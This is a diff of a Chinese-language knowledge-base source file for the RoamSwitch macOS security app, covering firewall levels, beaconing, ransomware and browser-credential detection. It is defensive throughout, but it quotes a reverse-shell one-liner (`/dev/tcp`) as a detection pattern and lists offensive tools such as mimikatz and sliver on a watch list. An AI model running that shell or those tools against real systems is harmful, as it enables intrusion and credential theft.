@@ -1,5 +1,5 @@
 // ─────────────────────────────────────────────────────────────────────────────
-// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.3.3 (build 234).
+// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.4.0 (build 236).
 // The RoamSwitch app is the source of truth. Do NOT edit this copy: changes here
 // are not compiled into the shipping app and are overwritten on the next sync.
 // Regenerate with ./scripts/sync-from-roamswitch.sh — see SYNC.md.
@@ -54,8 +54,8 @@ extension RoamSwitchKnowledgeBase {
                 summary: "将当前网络网关的 MAC 地址与已注册网络进行比对，自动应用各网络对应的保护级别。未注册的网络将应用「外出默认保护」的级别（初始值：最大锁定）。免费版即可使用。",
                 details: """
                 • 🟢 信任（开放 - 解除保护）：适用于家中等场所。解除防火墙，允许共享服务（SSH / SMB / 屏幕共享）和 AirDrop。
-                • 🟡 标准保护（防火墙和隐身模式）：适用于公司、网络共享（热点）等场所。通过 PF 数据包过滤和隐身模式阻止来自外部的探测，同时保留共享服务。
-                • 🔴 最大锁定（停用共享与 AirDrop）：适用于咖啡馆、公共 Wi-Fi 及未注册网络。阻止所有入站连接，停止文件共享和屏幕共享，并禁用 AirDrop。远程登录（SSH）不会停止，由防火墙拒绝来自其他设备的连接。
+                • 🟡 标准保护（防火墙和隐身模式）：适用于公司、网络共享（热点）等场所。macOS 防火墙阻止所有传入连接，并开启隐身模式。不会响应来自外部的 ping（ICMP 回显请求），经由 Tailscale 隧道的除外。与最大锁定不同，文件共享、屏幕共享和远程登录（SSH）不会停止，但其他设备无法使用。需要接受外部连接或响应 ping 的网络，请设为 🟢 信任。
+                • 🔴 最大锁定（阻断共享并停用 AirDrop）：适用于咖啡馆、公共 Wi-Fi 及未注册网络。阻止所有入站连接，拒绝来自外部的文件共享和屏幕共享连接（服务继续运行），并禁用 AirDrop。不会响应来自外部的 ping（ICMP 回显请求），经由 Tailscale 隧道的除外。远程登录（SSH）不会停止，由防火墙拒绝来自其他设备的连接。
                 • 判定机制：网络变化时获取网关的 MAC 地址并与已注册网络比对。对于 DHCP 续租、Wi-Fi 漫游等网关不变的路由事件，会抑制重新判定的开销。
                 • 内部结构：特权辅助程序 `RoamSwitchHelper`（通过 XPC）操作 `pfctl` 的专用锚点（anchor），在内核层面丢弃数据包。
                 • 手动覆盖：可在菜单「手动覆盖」中为每个级别选择「直到网络断开 (推荐)」「仅1小时」「仅4小时」「直到手动解除」（参见 set_manual_override）。
@@ -215,6 +215,22 @@ extension RoamSwitchKnowledgeBase {
                 """,
                 recommendation: "如果在外出时不使用 Bluetooth 设备，请启用此功能，防止周围的无线探测和非法配对。"
             ),
+            LocalizedEntry(
+                id: "feat_beacon_periodicity_watch",
+                title: "周期性通信检测 (Pro,默认关闭)",
+                summary: "当这台 Mac 上的某个程序以几乎固定的间隔,反复向同一个目标建立新连接时通知您。更新检查和同步程序会这样做,按固定周期联系自己服务器的恶意软件也会这样做,所以通知只说明这些连接是周期性的,不会阻止任何东西。仅限 Pro,默认关闭。",
+                details: """
+                • 打开方式:菜单项「周期性通信检测 (Pro)」。即使有 Pro,默认也是关闭的。它运行在 RoamSwitch 的网络扩展(与链接保护相同的那个)之上,所以扩展未获批准时什么都不做(`get_guard_status` 中显示为关闭,并带有 `system_extension_not_approved` 或 `system_extension_not_active`)。
+                • 什么算周期性:一个程序向一个目标发起的新的出站 TCP 连接,间隔至少 12 次,平均间隔在 20 秒到 15 分钟之间,离散程度(变异系数)不超过 0.2。它只说明连接是周期性的,不判断原因,因为更新检查、同步程序和健康检查也是周期性的。它不统计 UDP(QUIC);只保持一条连接不断开的程序不会建立新连接,所以看不到;间隔不规则的也不在范围内。
+                • 通知内容:写明程序和目标、平均间隔(秒)和连续连接的次数,并给出程序的路径、签名(团队 ID 或未签名)、离散程度、时间跨度(分钟)以及启动它的程序。同一个序列每天最多通知一次。一次发现很多个时,先逐条通知 5 个,其余合并成一条通知。只通知,不阻止任何东西。
+                • 一开始就不通知的:带有 30 家知名开发者(浏览器、同步、邮件和即时通讯、更新程序、开发工具,例如 Google、Microsoft、Mozilla、Dropbox、Slack、Zoom、Tailscale、Docker、GitHub、Anthropic)有效签名的程序,系统文件夹中 macOS 自带的程序,以及 RoamSwitch 自己的程序。Apple 的 ssh、scp、sftp 按固定间隔连接私有地址 22 端口的情况,不通知,只记在通知历史里。连接到 RoamSwitch 事件转发目标的通信始终会通知,也无法停止,因为不起作用的目标必须被看到。
+                • 停止通知:使用通知上的按钮,或在菜单项「已停止的周期性通信通知…」中输入。可以停止的有三种:签名的团队 ID(该开发者的所有程序,签名必须有效)、程序路径(仅该路径)、通信目标(主机名或 IP 地址,端口可省略,必须完全一致)。通知上有停止这家公司通知的按钮、停止这个程序通知的按钮和「仅停止此通信目标」。
+                • 按通信目标停止:「仅停止此通信目标」停止的是通知中的程序与该通信目标的组合,只针对这个程序连接该目标的情况。当一个程序连接很多目标时(例如运行虚拟机的应用),不必再停止整个程序。对于通知无法用团队 ID 或路径指明的程序(shell、解释器、python 或 curl 这类网络工具,或身份不明的程序),这个按钮会针对所有程序停止该目标。
+                • 已停止通知的列表把开发者名称显示为「开发者名称(团队 ID …)」,找不到名称时显示「开发者名称未知(团队 ID …)」。名称是添加条目时从签名中读取的,只用于显示,从不用于匹配。条目没有期限,在您恢复之前一直保持停止。列表最多 64 条,通知上的按钮每天最多能停止 20 条。窗口里的「恢复所有已停止的通知」可以清空列表。已停止的通知不会发送,也不会记入通知历史。
+                • MCP:`get_guard_status` 的 `beaconPeriodicityWatch` 项带有 `userExclusionCount` 和 `userExclusions`(kind、value、配对的程序、developerName、addedAt),只读。无法通过 MCP 停止或恢复任何通知。
+                """,
+                recommendation: "出现通知时,请确认程序的来源和通信目标。认识的话,用通知上的按钮停止它的通知。不认识的话,查看程序的路径、签名和启动它的程序。"
+            ),
         ]
     }
 
@@ -344,28 +360,31 @@ extension RoamSwitchKnowledgeBase {
                 summary: "在浏览器中打开可疑 URL 之前，仅在本机进行分析，根据 Unicode 同形异义字仿冒、子域名仿冒、高风险 TLD、明文 HTTP、直接使用 IP 等因素，以 100 分制诊断危险程度。免费版即可使用。",
                 details: """
                 • 打开方式：菜单「恶意软件防护」→「🔗 手动检查链接…」，或 MCP 工具 `audit_url_safety`。
+                • 通过 MCP：工具 `audit_url_safety` 执行相同的分析，默认只在这台 Mac 上进行。在此窗口中打开「让 AI 工具（MCP 的 audit_url_safety）也检查重定向目标和邮箱的 DNS」（默认关闭）后，对 AI 交来的链接还会追踪重定向、读取证书日期并查询邮箱的 DNS，绝不连接内部地址，每分钟最多 10 次。
                 • 防御化地址：可以直接粘贴威胁报告中写成 `hxxps://example[.]com` 这样的地址，分析前会先还原为原始地址。
                 • 同形异义字仿冒：检测使用西里尔字母、希腊字母等进行的仿冒（Punycode / `xn--`）。
                 • 子域名仿冒：分析像 `apple.com.login-verify.xyz` 这样混入知名品牌名称的结构。
                 • 高风险 TLD：对 `.xyz`、`.top`、`.tk`、`.icu` 等常被一次性钓鱼网站使用的 TLD 扣分。
                 • 明文 HTTP、直接使用 IP：对登录页面等未加密的 HTTP 以及裸 IP 地址 URL 发出警告。
                 • 威胁情报源：如果主机（或其上级域名）在链接防护所用的同一威胁情报源中，则判定为危险，并视为链接防护会拦截的链接。比对只读取本机已有的情报源文件，不会联网。
-                • 完全本地：不会将 URL 发送到外部诊断 API，因此机密 URL 和认证令牌不会泄露。仅在展开短链接（跟踪重定向）时，才会直接访问该 URL 本身。如果重定向目标是本机或内部网络的地址（回环、私有、云元数据），则不会连接，在此停止并在界面中说明原因。
+                • 通信范围：不会将 URL 发送到外部诊断 API，因此机密 URL 和认证令牌不会传给开发者或第三方诊断服务。仅在您手动检查链接时，才会向输入的 URL 及其重定向目标发送 HEAD 请求，以确认链接指向哪里（不获取页面正文，不发送 Cookie 和 Referer）。如果重定向目标是本机或内部网络的地址（回环、私有、云元数据），则不会连接，在此停止并在界面中说明原因。检查电子邮件地址时，还会查询该域名的 MX、SPF 和 DMARC DNS 记录。
                 """,
                 recommendation: "对于通过邮件或聊天收到的可疑链接，请不要直接点击，先用链接安全性诊断进行确认。"
             ),
             LocalizedEntry(
                 id: "feat_ransomware_canary_guard",
                 title: "勒索软件诱饵文件检测 & 自主气隙隔离、进程冻结 (Pro)",
-                summary: "在用户文件夹中放置隐藏的诱饵（金丝雀）文件，一旦检测到被篡改、删除或重命名，立即自动执行全面断网、停止共享服务，并暂停可疑进程（SIGSTOP）。",
+                summary: "在用户文件夹中放置隐藏的诱饵（金丝雀）文件，一旦检测到被篡改、删除或重命名，立即自动执行全面断网、拒绝来自外部的共享连接，并暂停可疑进程（SIGSTOP）。",
                 details: """
                 • 诱饵文件：在 `~/Library/Application Support/RoamSwitch/CanaryGuard/` 中放置 4 个，并在「文稿」「桌面」「下载」「图片」中放置以 `.roamswitch_security_canary_do_not_delete` 开头的隐藏文件。每个文件的 SHA-256 会被记录为基线。
                 • 检测：同时使用基于 kqueue 的实时监视和每 60 秒一次的定期检查。同一文件的连续事件以 10 秒冷却期防止重复处理。最近 60 秒内被修改的真实文件也会被记录为「可能受影响的文件」。
-                • 自动响应：① 应用程序防火墙锁定 ② 气隙隔离（通过 pf 阻断所有收发＋关闭 Wi-Fi 无线，feat_airgap_containment）③ 停止共享服务（SMB / 屏幕共享）④ 暂停（SIGSTOP）而非强制结束可疑进程 ⑤ 发送紧急通知并显示最前端的紧急弹窗。隔离期间远程登录（SSH）不会停止，由 pf 的全面阻断丢弃来自其他设备的连接。
+                • 自动响应：① 应用程序防火墙锁定 ② 气隙隔离（通过 pf 阻断所有收发＋关闭 Wi-Fi 无线，feat_airgap_containment）③ 拒绝来自外部的文件共享（SMB）和屏幕共享连接④ 暂停（SIGSTOP）而非强制结束可疑进程 ⑤ 发送紧急通知并显示最前端的紧急弹窗。隔离期间远程登录（SSH）不会停止，由 pf 的全面阻断丢弃来自其他设备的连接。
                 • 冻结的原因：由于通信已被阻断，已暂停的进程无法进一步扩大损害。如果是误报，解除时可恢复运行（SIGCONT），不会丢失数据。
                 • 找回文件：紧急弹窗会显示指向 No More Ransom 和日本警察厅页面（二者汇集了免费解密工具）的链接，以及前者的二维码（隔离期间这台 Mac 无法打开）。只有部分已被分析清楚的勒索软件才有解密工具，RoamSwitch 本身不会解密文件。
                 • 解除时：恢复网络和 Wi-Fi，恢复已暂停的进程，并重新生成被篡改的诱饵文件。
                 • 通用检测（熵分析，Pro）：即使加密没有触碰诱饵文件，也能根据写入 `Documents`、`Desktop`、`Downloads`、`Pictures` 的文件内容检测出来。整个文件的香农熵达到 7.92 以上的文件，在 5 秒内达到 20 个以上时，会被视为大规模加密的突发。为了应对只加密文件开头、或每隔一个 4KiB 以上的块加密一次的方式，还会检查每个 4KiB 的区间：有 2 个以上区间达到 7.9 以上、且大小在 16KiB 以上的文件也会计入。压缩格式的文件头完好的文件（ZIP、PDF、JPEG 等）不在检查范围内。区间判定不用于构建产物（`.o`、`.a`、`.rlib`、`.rmeta`、`.so`、`.dylib`、`.class`、`.pyc`、`.wasm` 等）以及 `target` 文件夹内的文件。针对更小的块，还会把文件开头的 256KiB 按 256 字节切成区间：看起来像随机数的区间（7.0 以上）占全部区间的 5%～30%，并以 4 个区间以上的同一间隔（例如每 2KiB 中的 256 字节）出现 8 处以上、且大小在 16KiB 以上的文件也会计入。像 PDF 或数据库里的压缩数据那样，看起来像随机数的区间只连成一整块的文件不计入。只加密 16 字节这类更细的块的方式，两种判定都看不到。要只关闭这两种区间判定、保留整个文件的判定，请执行 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.RansomwareEntropyWindowRule -bool false`。实测中，这些文件夹里的 3,531 个真实文件没有出现额外的检出。用 150 个真实文件模拟只加密开头、以及每隔一个 4KiB 以上的块加密一次的情形，整个文件的数值检出了 0～35%，区间判定检出了 100%。 256 字节的判定在一台 Mac 的 1,026,286 个普通文件（应用、库、缓存、Homebrew、开发文件夹）中没有检出，在把 150 个真实文件每 2KiB 中的 256 字节替换成随机字节的模拟中，150 个全部检出。
+                • 通用检测的动作：勒索软件规则（如熵分析检测）只有在写入进程或其父进程运行不属于任何软件包的新代码（一天内放在临时文件夹、下载、共享文件夹、外部宗卷或缓存中的代码）时，才会暂停进程。此时会暂停运行该代码的进程、它启动的进程以及上方的交互式 shell；暂停会一直持续，直到有人恢复或结束。其他情况下不会停止任何进程：它们会断开网络（Air-Gap）并发送通知；对部分模式只做记录，也不断网。诱饵文件检测在能确定写入进程时会暂停该进程。
+                • 没有完全磁盘访问权限时:RoamSwitch 读不到写入的内容,就无法确认一阵改写是不是加密。此时会记录这一阵改写(`get_incident_timeline` 中的 `record_only_content_unread`),并且每天通知一次;无论写入方的形态如何,都不会启动 Air-Gap,也不会暂停进程。要让它检查内容,请在系统设置的「隐私与安全性」→「完全磁盘访问权限」中打开 RoamSwitch。
                 • 默认值：首次激活 Pro 许可证时自动开启。检测历史可通过 MCP 的 `get_canary_status` 查看。可通过菜单中的「🚨 勒索软件防御模拟测试（验证运行）…」安全地进行测试。
                 • 放置数量:菜单项会显示“已放置 N/M”。一个都没放成时会带 ⚠️ 并显示原因。凭据蜜标同样如此,会统计未放置的原因(已有真实文件、存在符号链接、写入失败),并显示在 `get_honeytoken_status` 的 placement 中。
                 """,
@@ -380,6 +399,7 @@ extension RoamSwitchKnowledgeBase {
                 • 检测时快照：诱饵文件被触发时也会创建，但可能包含已加密的文件，不建议作为恢复来源。
                 • 保留模式：当检测时快照是最新的快照时（最长 7 天），会暂停创建新的事前快照并暂停清理旧快照，避免加密前的最后一代被挤掉。
                 • 取出：在菜单中选择「勒索软件恢复…」，即可把推荐快照（仍然存在的最新事前快照）中的文件或文件夹复制到 `~/RoamSwitch-Recovered/<快照ID>/`。不会覆盖已有文件，也不提供整体回滚。恢复始终由人工手动完成。
+                • 写入前的副本（保管库）：保管库开启时，受保护文件夹（文稿、桌面、图片、下载）中的文件在每次被改写或删除之前，其原始内容会被复制到保管库。攻击过程中可用空间减少时，macOS 可能会删除本地快照（在虚拟机中的测量：改写量超过可用空间时，约 41 秒后）。因此，要找回文件，请先从「勒索软件恢复…」窗口上方的副本取出到 `~/RoamSwitch-Recovered/vault/`，副本不涵盖的文件再从快照中取出。快照只是辅助手段。
                 • 限制：macOS 可能会在约 24 小时后自动删除本地快照（可用空间不足时更早），已经不存在的快照无法使用。取出文件需要在「完全磁盘访问权限」中允许 RoamSwitch（创建快照不需要）。
                 • MCP：只读的 `get_ransomware_recovery_snapshots` 可查看列表和推荐项（无法执行恢复）。
                 • Pro: 此窗口（列表与取出文件）和 MCP 工具属于 Pro 功能。快照的创建本身在非 Pro 下也会运行。
@@ -438,7 +458,7 @@ extension RoamSwitchKnowledgeBase {
                 • 通知：一条通知（Pro）加上事件时间线中的一条记录（来源 execRecorder，处置“仅通知”）。通知本身绝不会触发 Air-Gap 等隔离。
                 • 存储：分段的 JSON Lines，位于 /Library/Application Support/RoamSwitch/exec_log（仅 root 可读：0700/0600，因为命令行可能包含机密；应用、查看器和 MCP 服务器只能通过特权 Helper 读取），默认 200 MB·14 天（可更改；磁盘剩余空间超过 5% 且超过 1 GB 时，最近 72 小时的记录最多保留到该大小的 4 倍），崩溃安全的轮转。各分段以哈希链相连，可发现被删除、编辑或截断的分段（“验证哈希链”）；这是篡改检测，而非篡改防护。不会记录环境变量，但命令行参数中可能包含敏感信息。
                 • 负载控制：有界队列，过载时丢弃最旧的行（计数并显示），指数退避重启，关闭后 eslogger 会被完全停止。
-                • exec.offensive_tool_inventory 与 exec.offensive_tool_burst 的攻击工具名单新增了 chisel、ligolo、ligolo-ng、suo5、stowaway、iox、venom、mimikatz、certipy、rubeus、kerbrute、bloodhound、sharphound、sliver、havoc、godzilla、behinder、antsword、weevely、fscan、gogo、ehole、oneforall、ksubdomain、dnsx、subzy、tlsx、cdncheck 以及 impacket 系列工具。frp、nps、ngrok、ssh 日常也会使用，因此未加入。 exec.offensive_tool_burst 现在也覆盖可执行文件位于 /Users、/tmp、/private/tmp、/var/folders 等位置的程序（用 Go 或 Rust 编写、自己运行这些工具的智能体）。终端、ssh、login 下的链条仍不在范围内。
+                • exec.offensive_tool_inventory 与 exec.offensive_tool_burst 的攻击工具名单新增了 chisel、ligolo、ligolo-ng、suo5、stowaway、iox、venom、mimikatz、certipy、rubeus、kerbrute、bloodhound、sharphound、sliver、havoc、godzilla、behinder、antsword、weevely、fscan、gogo、ehole、oneforall、ksubdomain、dnsx、subzy、tlsx、cdncheck 以及 impacket 系列工具。frp、nps、ngrok、ssh 日常也会使用，因此未加入。 exec.offensive_tool_burst 现在也覆盖可执行文件位于 /Users、/tmp、/private/tmp、/var/folders 等位置的程序（用 Go 或 Rust 编写、自己运行这些工具的智能体）。从终端、ssh、login 启动的程序仍不在范围内。
                 • 查看与导出：菜单 → 恶意软件防护 →“进程执行记录…”（搜索、进程树、导出为 JSON Lines）。MCP 工具 `search_exec_events` 和 `get_process_tree`（Pro，只读）。 输出安全：进程路径、参数和签名ID可被攻击者任意构造，因此这些工具会去除控制字符、将每个字符串限制在300个字符以内、把已知的密钥格式和带密钥名称的参数值屏蔽为 ****，并在JSON之后追加第二个文本块，标明其为不可信的外部数据。搜索词（`query`）同样只与已屏蔽的命令行进行匹配（被屏蔽的值无法通过搜索找到），长度至少为3个字符，且带搜索词的查询按会话限制频率，因此无法借助搜索逐字符探测密钥。应用自带的查看窗口则会对您自己的日志进行全文搜索。
                 """,
                 recommendation: "如果需要用于事件排查的执行历史，可以启用，并请先在“完全磁盘访问权限”中允许 RoamSwitch。请把通知当作需要在日志中核实的线索，而不是入侵的证据。"
@@ -492,7 +512,7 @@ extension RoamSwitchKnowledgeBase {
                 summary: "每隔几秒检查已登录用户的Shell或解释器的输入输出是否变成了通往外部服务器的TCP连接，并在疑似反向Shell时发出通知。仅限Pro版，默认开启。",
                 details: """
                 • 打开方式：通过菜单栏项“🐚/✅ 持续监视反向Shell (Pro)”切换。
-                • 原理：每4秒用 libproc 读取进程列表以及各进程打开的文件描述符。不运行 lsof 等外部命令，也不读取连接的内容。
+                • 原理：每4秒用 libproc 读取进程列表以及各进程打开的文件描述符。不运行 lsof 等外部命令，也不读取连接的内容。安装了 RoamSwitch 网络扩展时,扩展一发现对外的 TCP 连接,就会立即只检查持有该连接的进程。每 4 秒一次的检查照常运行,没有扩展时也一样。
                 • 检测的形式：(1) Shell或解释器（sh、bash、zsh、python、perl、ruby、php、node 等）的输入（0号）和输出（1号）是同一个已建立的对外TCP连接（如 `bash -i >& /dev/tcp/H/P 0>&1`，或用 dup2 接管套接字的 Python 单行命令）。(2) nc、ncat、socat 通过 `-e`、`--exec` 或 `exec:` 把另一个程序接到连接上。(3) 在 nc 旁边，由同一父进程启动了输入输出均为管道的 Shell（使用 `mkfifo` 的循环；Mac 自带的 nc 没有 `-e`，所以会用这种形式）。
                 • 监视的对端：默认仅限公网地址。家庭局域网、Tailscale（100.64.0.0/10）和容器不在监视范围内，以免远程开发和 ProxyCommand 造成误报。打开菜单项“反向 Shell 检测：也检测本地网络内的连接对象”（或 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.ReverseShellWatch.IncludePrivateV1 -bool true`）后，这些也会被监视；环回地址始终不监视。
                 • 对外连接的判定：由监听端口接受的连接，或本地端口小于 49152 的连接，不视为反向Shell。
@@ -523,6 +543,21 @@ extension RoamSwitchKnowledgeBase {
                 • 失去 Pro 授权后会自动关闭。
                 """,
                 recommendation: "收到通知后，请确认网络名称以及显示的DNS服务器或路由器。如果更换过路由器或运营商，请接受；如果没有印象，请停止使用该网络。"
+            ),
+            LocalizedEntry(
+                id: "feat_browser_credential_watch",
+                title: "浏览器凭据访问监控 (Pro,默认关闭)",
+                summary: "当浏览器以外的程序读取浏览器保存的密码或 Cookie 文件时通知您。仅限 Pro,默认关闭,只通知。备份程序这类您认识的程序可以设为例外。",
+                details: """
+                • 打开方式:菜单项「浏览器凭据访问监控 (Pro)」。即使有 Pro,默认也是关闭的。谁打开了文件由 Endpoint Security 扩展得知;没有扩展时,改为自己监视文件的变化,事后用 lsof 查找程序,所以有时无法确定是哪个程序。
+                • 监视对象:Chrome、Brave、Edge、Vivaldi、Chromium、Arc、Opera 和 Opera GX 的已保存密码和 Cookie 文件(Login Data、Cookies),Firefox 的 logins.json、key4.db、cookies.sqlite,以及只有在 macOS 允许 RoamSwitch 读取该文件夹时才监视的 Safari Cookies.binarycookies。浏览器自己的读取不通知。
+                • 通知内容:写明存储位置、程序(完整路径和 PID)、它的父进程和命令。不认识的程序的读取,可能是窃取凭据的恶意软件(MITRE T1539)。只通知,不会切断网络。
+                • 例外(Pro):rsync、restic、Carbon Copy Cloner 这类备份程序按设计就会读取这些文件。使用通知上的按钮,或在菜单项「已停止的浏览器凭据通知…」中输入,即可设为例外。条目是签名的团队 ID(该开发者的所有程序,签名必须有效)或程序路径(仅该路径;路径不带签名,所以之后放在同一路径的其他文件也会匹配)。条目没有期限。列表最多 64 条,通知上的按钮每天最多能停止 20 条。窗口里的「恢复所有已停止的通知」可以清空列表。
+                • 通用工具没有按钮:关于 sh、python、curl 这类 shell、解释器或网络工具的通知不显示按钮,因为设为例外会隐藏通过它运行的所有脚本。这类例外只能在窗口中输入来添加。
+                • 例外访问的处理:不显示横幅,也不产生通知历史条目。它会作为信息(「由用户设为例外」)记入安全活动记录(`get_incident_timeline`,source 为 browserCredentialWatch),不会出现在 `get_browser_credential_watch_status` 的 `recentEvents` 中。监控保持开启,并算作正在运行。
+                • MCP:`get_guard_status` 的 `browserCredentialWatchGuard` 项带有 `userExclusionCount` 和 `userExclusions`(kind、value、developerName、addedAt),只读。无法通过 MCP 添加例外。
+                """,
+                recommendation: "如果不是您自己装的程序,请把通知当作真实情况:查明程序的来源,结束它,并更改该浏览器中保存的密码。只把您有意安装的程序(例如备份工具)设为例外。"
             ),
         ]
     }
@@ -587,7 +622,7 @@ extension RoamSwitchKnowledgeBase {
                 • 记录文件无法读取时(损坏或没有权限),会显示为读取失败,而不是空列表(活动日志窗口,以及 `get_incident_timeline` 中 recordFile 为 unreadable)。损坏的文件会在写入下一条记录之前另存为 .bak(不会被覆盖或删除)。
                 • 记录链：每条记录都带有上一条记录的哈希（prevHash，SHA-256）。若记录的一部分被改写或删除而导致链条对不上，活动日志窗口会显示横幅，`get_incident_timeline` 会在 chain 和 chainBreak 中指出。这只是警告，能读取的记录仍全部显示。由于没有密钥，无法分辨整个文件被重写的情况。
                 • 监视中断：生成记录的检测在记录前 5 分钟到后 1 分钟之间输入中断（或当前正在中断）时，会加上 blindNear，活动日志中也会注明可能漏掉了相关事件。
-                • 归并方式：`get_incident_timeline` 的 incidents 除了按原因链和同一进程归并外，还会把同一来源地址（SSH 来源、端口扫描来源、反弹 Shell 的对端；60 分钟以内）和同一 SSH 会话（sshSession）的记录归为一起。归并是自动推测，并不证明是同一次攻击。
+                • 归并方式：`get_incident_timeline` 的 incidents 除了按由启动关系连到同一原因的进程和同一进程归并外，还会把同一来源地址（SSH 来源、端口扫描来源、反弹 Shell 的对端；60 分钟以内）和同一 SSH 会话（sshSession）的记录归为一起。归并是自动推测，并不证明是同一次攻击。
                 """,
                 recommendation: "发生自动阻断后，请结合此历史与通知历史进行确认，以帮助查明原因并防止再次发生。"
             ),
@@ -833,14 +868,15 @@ extension RoamSwitchKnowledgeBase {
                 • 不适用项的处理：受信任网络上的防火墙和隐身模式、远程登录禁用时的 SSH、辅助程序未连接时的 Sudo 审计将标记为 N/A，并从评分计算中排除。
                 • 22. 新增的受信任证书（证书颁发机构）（`trust_anchors`，网络防御）：针对用户域和管理员域读取 `security dump-trust-settings`。只有当人、管理员或描述文件设置过时，证书才会带有信任设置，所以列出的证书都是有人添加的；Apple 自带的根证书不计入，信任结果为“deny”（不信任）的证书也不计入。如果新增证书的名称看起来像拦截工具（mitm、proxy、charles、fiddler、burp、portswigger、zscaler、netskope、squid、inspection、sslsplit），该项不合格并列出名称（最多 3 个）。其他新增证书（公司根证书、mkcert 等）作为信息显示，该项合格（如果是你自己设置的就没有问题）。无法读取该命令时，该项为“无法确认”。原因：读取加密通信（包括密码和 API 密钥）的代理，需要 Mac 信任它的证书颁发机构。看不到的内容：应用自带的证书，以及证书是何时添加的；新增的证书出现时也不会通知。检测覆盖：T1553.004（部分）。不会更改任何内容，也不会发送任何内容。
                 • 23. 易被利用的漏洞 (已安装的软件)（`package_cve_exposure`，系统健壮性）：检查 Homebrew 软件包和 PHP。将通过 `brew list --versions` 读取的 Homebrew 软件包，与更新程序下发的带签名的已知 CVE 数据（Homebrew 用）以及每天下发的 CISA KEV 列表比对。若 CISA 确认已被利用（KEV）的漏洞，或 EPSS 达到 90% 以上的漏洞，仍留在受影响的版本中，则判为不合格，并显示软件包名和 CVE 编号（状态栏最多 3 个）。风险接受未到期的项目不计入。对于 PHP，读取 Homebrew、MAMP、Herd 和 PATH 中可执行文件的版本，以及 php.ini、FPM 和 Apache 的设置。版本早于修复版本（两个严重漏洞 CVE-2026-109618 和 CVE-2026-109619，修复版本为 8.2.35、8.3.36、8.4.27、8.5.12；8.1 及更早版本没有修复版本），或满足 CVE-2026-115560 的条件（设置为 php_binary 或 php_serialize、应用代码用 ini_set() 切换、upload_progress 已启用，三者同时具备；目前没有修复版本）时判为不合格。mod_php 或启用 upload_progress 等中等及以下的提示不会判为不合格。数据中收录的 Homebrew php 按数据统计，不会重复计算。PHP 可执行文件仅在显示版本时启动。不进行网络通信。结果保留 30 分钟，20 秒内未完成则显示“无法确认”。没有 Homebrew 软件包也没有 PHP 时判为不适用，不计入分数。没有数据时同样显示“无法确认”。无法看到的内容包括：非 Homebrew 安装的 PHP 以外的软件、数据中没有对应条目的漏洞，以及在最新 KEV 列表之后才列入 KEV 的 CVE（详情栏会显示数据版本和 KEV 日期）。PHP 的会话文件由 Web shell 检测规则的扫描读取，不在本项目中。状态栏会显示已安装软件包中数据收录的数量。
-                • 24. 通过 Tailscale 的暴露（`overlay_exposure`，网络防御）：这台 Mac 加入 tailnet 时，检查 tailnet 一侧能看到什么。在没有开启 Tailscale 入站阻止（shields up）的情况下，如果有 SSH、文件共享、远程控制、数据库、无认证的 AI 推理服务器等高风险端口在 tailnet 可达的位置监听，则不合格。只统计绑定在通配地址或 tailnet 地址（100.64.0.0/10、fd7a:115c:a1e0::/48）上的监听，只绑定在局域网地址或回环地址上的监听不计入。ngrok 或 cloudflared 与 Tailscale 同时运行时也不合格（按可执行文件名判断）。作为 Exit Node 或 Subnet 路由对外通告，以及 Tailscale SSH，只显示状态，不算不合格。读取的内容是 `tailscale status --json`（只看是否在运行）、`tailscale debug prefs`（只取 ShieldsUp、AdvertiseRoutes、RunSSH 三项，其余丢弃，不记录密钥等）、监听端口列表和正在运行的程序名。不向外部发送任何内容，也不更改任何设置。找不到 Tailscale 或它没有运行时，该项不适用，不计入分数。不会读取 tailnet 的访问控制 (ACL)，因此被 ACL 隐藏的端口也会被指出。不会因为有 macOS 防火墙就判为合格。要阻止入站连接，请运行 `sudo tailscale set --shields-up`（这台 Mac 连向其他设备的连接不受影响）。
+                • 24. 通过 Tailscale 的暴露（`overlay_exposure`，网络防御）：这台 Mac 加入 tailnet 时，检查 tailnet 一侧能看到什么。在没有开启 Tailscale 入站阻止（shields up）的情况下，如果有 SSH、文件共享、远程控制、数据库、无认证的 AI 推理服务器等高风险端口在 tailnet 可达的位置监听，则不合格。只统计绑定在通配地址或 tailnet 地址（100.64.0.0/10、fd7a:115c:a1e0::/48）上的监听，只绑定在局域网地址或回环地址上的监听不计入。ngrok 或 cloudflared 与 Tailscale 同时运行时也不合格（按可执行文件名判断）。作为 Exit Node 或 Subnet 路由对外通告，以及 Tailscale SSH，只显示状态，不算不合格。读取的内容是 `tailscale status --json`（只看是否在运行）、`tailscale debug prefs`（只取 ShieldsUp、AdvertiseRoutes、RunSSH 三项，其余丢弃，不记录密钥等）、监听端口列表和正在运行的程序名。不向外部发送任何内容，也不更改任何设置。找不到 Tailscale 或它没有运行时，该项不适用，不计入分数。当高风险端口可达且入站拦截未开启时，还会读取 `tailscale debug netmap`（只读 PacketFilter，即此设备收到的 ACL 规则；输出中的密钥等会被丢弃，也不记录任何内容）。被这些规则限定为特定单个设备的端口会显示为“N 个来源”，不再指出；没有任何规则允许的端口同样不指出。这绝不表示 ACL 正确。无法确定地读取规则时（命令不被允许或失败、输出不是预期的 JSON、规则使用通配符、范围或能力），判定与没有 ACL 时相同，端口仍会被指出。不会因为有 macOS 防火墙就判为合格。要阻止入站连接，请运行 `sudo tailscale set --shields-up`（这台 Mac 连向其他设备的连接不受影响）。
                 • 25. SNMP 暴露情况（`snmp_exposure`，端口暴露）：读取 macOS 自带的 SNMP 服务（snmpd）的配置。在 /etc/snmp/snmpd.conf 以及 snmpd.conf.d、snmpd.d 中的 *.conf 里，如果有一行仍使用 SNMP 的默认团体名，且没有限制来源和 OID（rocommunity、rwcommunity，或来源为 default 的 com2sec），则不合格。snmpd 正在监听（UDP 161 绑定在非回环地址）时是强警告；已停止时，警告的含义是一旦启用就会暴露。默认配置只限定了一个 OID，所以合格，且 snmpd 出厂时是禁用的。仅在监听但配置没有问题（例如只用 SNMPv3）时，不判为不合格。只读取配置文件和 `netstat -an -p udp` 的输出，不会启动 snmpd，也不会向外部发送任何通信。团体名不会显示也不会记录。snmpd.conf 里的 include 行不会被跟随。
